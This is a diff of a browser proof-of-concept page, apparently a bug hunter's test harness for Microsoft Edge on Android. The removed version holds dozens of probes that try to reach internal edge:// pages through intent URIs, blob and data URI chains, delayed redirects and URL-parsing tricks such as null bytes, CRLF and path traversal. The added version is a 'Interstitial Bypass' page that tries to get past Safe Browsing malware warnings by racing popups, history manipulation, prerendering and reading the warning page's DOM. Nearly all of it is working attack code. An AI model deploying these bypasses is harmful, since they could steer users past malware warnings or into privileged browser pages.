@@ -3,193 +3,74 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Edge Android Intent/Scheme Test</title>
+<title>Interstitial Bypass</title>
 <style>
-body{font-family:monospace;padding:12px;background:#111;color:#0f0}
-button{display:block;width:100%;margin:6px 0;padding:10px;background:#222;color:#0f0;border:1px solid #0f0;font-family:monospace;font-size:14px;text-align:left;cursor:pointer}
-button:active{background:#0f0;color:#000}
-h2{color:#ff0;margin:18px 0 6px;font-size:15px}
-.note{color:#888;font-size:12px;margin:4px 0 12px}
-#log{background:#000;border:1px solid #333;padding:8px;margin-top:16px;max-height:300px;overflow-y:auto;font-size:12px;white-space:pre-wrap}
+body{font-family:monospace;padding:10px;background:#111;color:#0f0}
+button{display:block;width:100%;margin:4px 0;padding:8px;background:#222;color:#0f0;border:1px solid #0f0;font-size:13px;text-align:left}
+h3{color:#ff0;margin:14px 0 4px}
+#log{background:#000;border:1px solid #333;padding:6px;margin-top:12px;max-height:200px;overflow-y:auto;font-size:11px;white-space:pre-wrap}
 </style>
 </head>
 <body>
 
-<h1>Edge Android Intent/Scheme PoC</h1>
+<h2>Edge Interstitial Bypass</h2>
+<p>Bad URL: <input id="bad" value="https://testsafebrowsing.appspot.com/s/malware.html" style="width:95%;background:#222;color:#0f0;border:1px solid #333;padding:4px;font-family:monospace"></p>
 
-<h2>A. Direct Scheme Navigation</h2>
-<div class="note">Test apakah web page bisa navigate ke internal Edge pages</div>
-<button onclick="go('microsoft-edge://flags')">microsoft-edge://flags</button>
-<button onclick="go('edge://flags')">edge://flags</button>
-<button onclick="go('microsoft-edge://settings')">microsoft-edge://settings</button>
-<button onclick="go('microsoft-edge://settings/passwords')">microsoft-edge://settings/passwords</button>
-<button onclick="go('edge://inspect')">edge://inspect</button>
-<button onclick="go('edge://net-internals')">edge://net-internals</button>
-<button onclick="go('edge://blob-internals')">edge://blob-internals</button>
-<button onclick="go('chrome://flags')">chrome://flags (fallback)</button>
+<h3>Race</h3>
+<button onclick="race(50)">open bad → replace 50ms</button>
+<button onclick="race(200)">open bad → replace 200ms</button>
+<button onclick="race(1000)">open bad → replace 1000ms</button>
 
-<h2>B. JavaScript Navigation</h2>
-<button onclick="jsNav('microsoft-edge://flags')">location.href = edge://flags</button>
-<button onclick="jsReplace('microsoft-edge://settings')">location.replace(edge://settings)</button>
-<button onclick="jsOpen('microsoft-edge://flags')">window.open(edge://flags)</button>
-<button onclick="jsAssign('microsoft-edge://settings')">location.assign(edge://settings)</button>
+<h3>History</h3>
+<button onclick="hist()">pushState → bad → back</button>
 
-<h2>C. Intent URIs</h2>
-<div class="note">Android intent system → Edge internal</div>
-<button onclick="go('intent://flags#Intent;scheme=edge;package=com.microsoft.emmx;end')">intent → edge://flags</button>
-<button onclick="go('intent://settings#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;end')">intent → edge://settings</button>
-<button onclick="go('intent://settings/passwords#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;end')">intent → passwords</button>
-<button onclick="go('intent://#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;S.url=edge://flags;end')">intent extra url=edge://flags</button>
-<button onclick="go('intent://example.com#Intent;scheme=https;package=com.microsoft.emmx;S.com.microsoft.emmx.intent.extra.OPEN_IN_INPRIVATE=true;end')">Force InPrivate via intent</button>
+<h3>Iframe</h3>
+<button onclick="ifr(false)">iframe bad URL</button>
+<button onclick="ifr(true)">sandboxed iframe bad URL</button>
 
-<h2>D. Redirect to Scheme</h2>
-<div class="note">Delayed redirect — cek apakah ada race</div>
-<button onclick="delayNav('microsoft-edge://flags',100)">100ms delay → edge://flags</button>
-<button onclick="delayNav('microsoft-edge://flags',500)">500ms delay → edge://flags</button>
-<button onclick="delayNav('microsoft-edge://flags',1500)">1500ms delay → edge://flags</button>
-<button onclick="historyTrick()">pushState + replace → edge://flags</button>
+<h3>Popup close</h3>
+<button onclick="popclose(100)">open bad → close 100ms</button>
+<button onclick="popclose(500)">open bad → close 500ms</button>
 
-<h2>E. Iframe / Embed</h2>
-<button onclick="iframeTest('microsoft-edge://settings')">iframe edge://settings</button>
-<button onclick="iframeTest('edge://flags')">iframe edge://flags</button>
-<button onclick="objectTest('microsoft-edge://settings')">object embed edge://settings</button>
+<h3>Meta refresh</h3>
+<button onclick="meta()">popup meta refresh → bad</button>
 
-<h2>F. Blob/Data URI Chain</h2>
-<button onclick="blobNav()">blob → edge://flags</button>
-<button onclick="dataNav()">data URI → edge://flags</button>
-<button onclick="blobIframe()">blob iframe → edge://settings</button>
+<h3>Blob/Data chain</h3>
+<button onclick="blob()">blob → bad</button>
+<button onclick="data()">data URI → bad</button>
 
-<h2>G. URL Parsing Confusion</h2>
-<div class="note">Fragment, encoding, newline tricks</div>
-<button onclick="go('microsoft-edge://settings%00passwords')">null byte: settings%00passwords</button>
-<button onclick="go('microsoft-edge://flags%23enable-experimental')">encoded fragment</button>
-<button onclick="go('microsoft-edge:///settings')">triple slash</button>
-<button onclick="go('microsoft-edge://settings/../flags')">path traversal ../flags</button>
-<button onclick="go('microsoft-edge://settings/./passwords')">dot path ./passwords</button>
-<button onclick="go('intent://evil.com%23%40edge-settings#Intent;scheme=https;package=com.microsoft.emmx;end')">URL confusion @</button>
-<button onclick="go('microsoft-edge://settings%0d%0aX-Inject:true')">CRLF injection</button>
-<button onclick="go('Microsoft-Edge://FLAGS')">case variation</button>
-<button onclick="go('MICROSOFT-EDGE://flags')">full uppercase scheme</button>
-<button onclick="go('microsoft-edge:flags')">single colon no slash</button>
-<button onclick="go('microsoft-edge:////flags')">quadruple slash</button>
+<h3>Prerender</h3>
+<button onclick="prerender()">speculation rules → bad</button>
+<button onclick="prefetch()">prefetch → bad</button>
 
-<h2>H. Meta/Anchor Tricks</h2>
-<button onclick="metaRefresh('microsoft-edge://flags')">meta refresh → edge://flags</button>
-<button onclick="anchorClick('microsoft-edge://settings')">create anchor + click()</button>
-<button onclick="formSubmit()">form action=edge://flags submit</button>
+<h3>DOM read</h3>
+<button onclick="domread()">open bad → read interstitial DOM</button>
 
 <div id="log"></div>
 
 <script>
-function log(msg) {
-    var d = document.getElementById('log');
-    d.textContent = new Date().toTimeString().slice(0,8) + ' ' + msg + '\n' + d.textContent;
-}
+var B=()=>document.getElementById('bad').value;
+var L=m=>{var d=document.getElementById('log');d.textContent=new Date().toTimeString().slice(0,8)+' '+m+'\n'+d.textContent};
 
-function go(url) {
-    log('navigate: ' + url);
-    try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
-}
+function race(ms){var w=window.open(B());setTimeout(()=>{try{w.location.replace('https://example.com');L('replaced @'+ms)}catch(e){L('ERR:'+e.message)}},ms)}
 
-function jsNav(url) {
-    log('location.href = ' + url);
-    try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
-}
+function hist(){history.pushState({},'','/safe');setTimeout(()=>location.href=B(),50);setTimeout(()=>history.back(),400)}
 
-function jsReplace(url) {
-    log('location.replace: ' + url);
-    try { location.replace(url); } catch(e) { log('ERR: ' + e.message); }
-}
+function ifr(sb){var f=document.createElement('iframe');f.src=B();if(sb)f.sandbox='allow-scripts';f.style='width:100%;height:150px;border:1px solid #f00';document.body.appendChild(f);L('iframe'+(sb?' sandboxed':''))}
 
-function jsOpen(url) {
-    log('window.open: ' + url);
-    try { window.open(url); } catch(e) { log('ERR: ' + e.message); }
-}
+function popclose(ms){var w=window.open(B());setTimeout(()=>{try{w.close();L('closed @'+ms)}catch(e){L('ERR:'+e.message)}},ms)}
 
-function jsAssign(url) {
-    log('location.assign: ' + url);
-    try { location.assign(url); } catch(e) { log('ERR: ' + e.message); }
-}
+function meta(){var w=window.open('');w.document.write('<meta http-equiv="refresh" content="0;url='+B()+'">');w.document.close();L('meta refresh')}
 
-function delayNav(url, ms) {
-    log('delay ' + ms + 'ms → ' + url);
-    setTimeout(function() {
-        try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
-    }, ms);
-}
+function blob(){var b=new Blob(['<script>location.href="'+B()+'"<\/script>'],{type:'text/html'});window.open(URL.createObjectURL(b));L('blob')}
 
-function historyTrick() {
-    log('pushState + replace → edge://flags');
-    history.pushState({}, '', '/safe-page');
-    setTimeout(function() {
-        try { location.replace('microsoft-edge://flags'); } catch(e) { log('ERR: ' + e.message); }
-    }, 300);
-}
+function data(){window.open('data:text/html,<script>location.href="'+B()+'"<\/script>');L('data uri')}
 
-function iframeTest(url) {
-    log('iframe: ' + url);
-    var f = document.createElement('iframe');
-    f.src = url;
-    f.style.cssText = 'width:100%;height:200px;border:1px solid #0f0';
-    document.body.appendChild(f);
-    f.onerror = function() { log('iframe error'); };
-}
+function prerender(){var s=document.createElement('script');s.type='speculationrules';s.textContent=JSON.stringify({prerender:[{source:'list',urls:[B()]}]});document.head.appendChild(s);setTimeout(()=>location.href=B(),1000);L('prerender')}
 
-function objectTest(url) {
-    log('object: ' + url);
-    var o = document.createElement('object');
-    o.data = url;
-    o.style.cssText = 'width:100%;height:200px;border:1px solid #ff0';
-    document.body.appendChild(o);
-}
+function prefetch(){var l=document.createElement('link');l.rel='prefetch';l.href=B();document.head.appendChild(l);setTimeout(()=>location.href=B(),1000);L('prefetch')}
 
-function blobNav() {
-    log('blob → edge://flags');
-    var b = new Blob(['<script>location.href="microsoft-edge://flags"<\/script>'], {type:'text/html'});
-    var u = URL.createObjectURL(b);
-    window.open(u);
-}
-
-function dataNav() {
-    log('data URI → edge://flags');
-    window.open('data:text/html,<script>location.href="microsoft-edge://flags"<\/script>');
-}
-
-function blobIframe() {
-    log('blob iframe → edge://settings');
-    var b = new Blob(['<script>location.href="microsoft-edge://settings"<\/script>'], {type:'text/html'});
-    var u = URL.createObjectURL(b);
-    var f = document.createElement('iframe');
-    f.src = u;
-    f.style.cssText = 'width:100%;height:200px;border:1px solid #f00';
-    document.body.appendChild(f);
-}
-
-function metaRefresh(url) {
-    log('meta refresh → ' + url);
-    var m = document.createElement('meta');
-    m.httpEquiv = 'refresh';
-    m.content = '0;url=' + url;
-    document.head.appendChild(m);
-}
-
-function anchorClick(url) {
-    log('anchor click → ' + url);
-    var a = document.createElement('a');
-    a.href = url;
-    document.body.appendChild(a);
-    a.click();
-}
-
-function formSubmit() {
-    log('form submit → edge://flags');
-    var f = document.createElement('form');
-    f.action = 'microsoft-edge://flags';
-    f.method = 'GET';
-    document.body.appendChild(f);
-    f.submit();
-}
+function domread(){var w=window.open(B());setTimeout(()=>{try{L('DOM: '+w.document.body.innerText.slice(0,200))}catch(e){L('ERR:'+e.message)}},2000)}
 </script>
-
 </body>
 </html>
